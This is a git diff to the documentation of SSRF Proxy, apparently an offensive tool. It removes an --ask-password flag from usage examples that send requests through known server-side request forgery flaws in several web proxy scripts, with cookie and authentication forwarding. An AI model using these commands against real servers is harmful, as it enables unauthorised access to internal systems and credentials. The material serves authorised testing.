@@ -23,7 +23,7 @@ This section contains SSRF Proxy usage patterns for known SSRF vulnerabilities.
 **Usage**
 
 ```sh
-$ ssrf-proxy --guess-mime --guess-status --ask-password
+$ ssrf-proxy --guess-mime --guess-status
   --forward-cookies --body-to-uri --auth-to-uri
   --rules base64,urlencode
   --url "http://poxy.local/poxy/index.php?q=xxURLxx&hl=1e9" 
@@ -48,7 +48,7 @@ $ ssrf-proxy --guess-mime --guess-status --ask-password
 **Usage**
 
 ```sh
-$ ssrf-proxy --guess-mime --guess-status --ask-password
+$ ssrf-proxy --guess-mime --guess-status
   --forward-method --forward-headers --forward-body
   --rules urlencode
   --cookie "s=<COOKIE>"
@@ -74,7 +74,7 @@ $ ssrf-proxy --guess-mime --guess-status --ask-password
 **Usage**
 
 ```sh
-$ ssrf-proxy --guess-mime --guess-status --ask-password
+$ ssrf-proxy --guess-mime --guess-status
   --forward-method --forward-headers --forward-body
   --rules urlencode
   --unescape
@@ -101,7 +101,7 @@ $ ssrf-proxy --guess-mime --guess-status --ask-password
 **Usage**
 
 ```sh
-$ ssrf-proxy --guess-mime --guess-status --ask-password
+$ ssrf-proxy --guess-mime --guess-status
   --forward-method --forward-headers --forward-body
   --rules urlencode
   --unescape
@@ -128,7 +128,7 @@ $ ssrf-proxy --guess-mime --guess-status --ask-password
 **Usage**
 
 ```sh
-$ ssrf-proxy --guess-mime --guess-status --ask-password
+$ ssrf-proxy --guess-mime --guess-status
   --forward-method --forward-headers --forward-body
   --match '\}\)\(\);</script>(.+)'
   --url "http://miniProxy.local/miniProxy/miniProxy.php/xxURLxx"
@@ -151,13 +151,13 @@ $ ssrf-proxy --guess-mime --guess-status --ask-password
 **Usage**
 
 ```sh
-$ ssrf-proxy --guess-mime --guess-status --ask-password
+$ ssrf-proxy --guess-mime --guess-status
   --body-to-uri --cookies-to-uri
   --rules urlencode
   --url "http://cors-proxy.local/cors-proxy/index.php?get=xxURLxx"
 ```
 
-* The proxy returns the response, so `--guess-status` can be used.
+* `--guess-status` can be used as the proxy returns the response.
 * `--auth-to-uri` can be used as the proxy supports authentication in URLs.
 * The default `--match` is sufficient as the response body contains only the HTTP response.
 * `--rules urlencode` should be used as the xxURLxx placeholder exists within the query string.
@@ -175,13 +175,13 @@ $ ssrf-proxy --guess-mime --guess-status --ask-password
 **Usage**
 
 ```sh
-$ ssrf-proxy --guess-mime --guess-status --ask-password
+$ ssrf-proxy --guess-mime --guess-status
   --body-to-uri --cookies-to-uri
   --rules noproto
   --url "http://corsproxy.local:1337/xxURLxx"
 ```
 
-* The proxy returns the response, so `--guess-status` can be used.
+* `--guess-status` can be used as the proxy returns the response.
 * `--auth-to-uri` can be used as the proxy supports authentication in URLs.
 * The default `--match` is sufficient as the response body contains only the HTTP response.
 * `--rules noproto` must be used as corsproxy does not accept a URL scheme in the destination URL.
@@ -200,7 +200,7 @@ $ ssrf-proxy --guess-mime --guess-status --ask-password
 **Usage**
 
 ```sh
-$ ssrf-proxy --guess-mime --guess-status --ask-password
+$ ssrf-proxy --guess-mime --guess-status
   --body-to-uri --cookies-to-uri
   --rules urlencode
   --url 'http://geonode.local/proxy/?url=xxURLxx'
@@ -224,13 +224,13 @@ $ ssrf-proxy --guess-mime --guess-status --ask-password
 **Usage**
 
 ```sh
-$ ssrf-proxy --guess-mime --guess-status --ask-password
+$ ssrf-proxy --guess-mime --guess-status
   --body-to-uri --cookies-to-uri
   --rules urlencode
   --url "http://simplecartjs.local/simplecart-js/test/inc/get-raw-javascript.php?file=http://example.com/"
 ```
 
-* The proxy returns the response, so `--guess-status` and `--ask-password` can be used.
+* `--guess-status` can be used as the proxy returns the response.
 * The default `--match` is sufficient as the response body contains only the HTTP response.
 * `--auth-to-uri` can be used as the proxy supports authentication in URLs.
 * `--rules urlencode` should be used as the xxURLxx placeholder exists within the query string.
